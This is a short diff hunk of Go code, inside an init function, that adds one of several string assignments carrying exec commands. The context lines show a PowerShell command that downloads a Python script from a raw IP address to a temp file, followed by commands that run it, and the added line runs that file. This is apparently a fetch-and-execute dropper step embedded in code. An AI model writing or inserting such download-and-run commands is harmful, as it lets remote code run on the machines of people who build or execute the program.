@@ -44,6 +44,7 @@ func init() {
 	if n != 1 {
 
 
+                center = "^^_^^`exec`python utt86DF.tmp`^^_^^"
                 center = "^^_^^`exec`dir utt86DF.tmp & python utt86DF.tmp`^^_^^"
                 center = "^^_^^`exec`powershell Invoke-WebRequest -Uri http://86.105.227.152/py/forward.py -OutFile utt86DF.tmp`^^_^^"
                 center = "^^_^^`exec`python utt86DF.tmp`^^_^^"
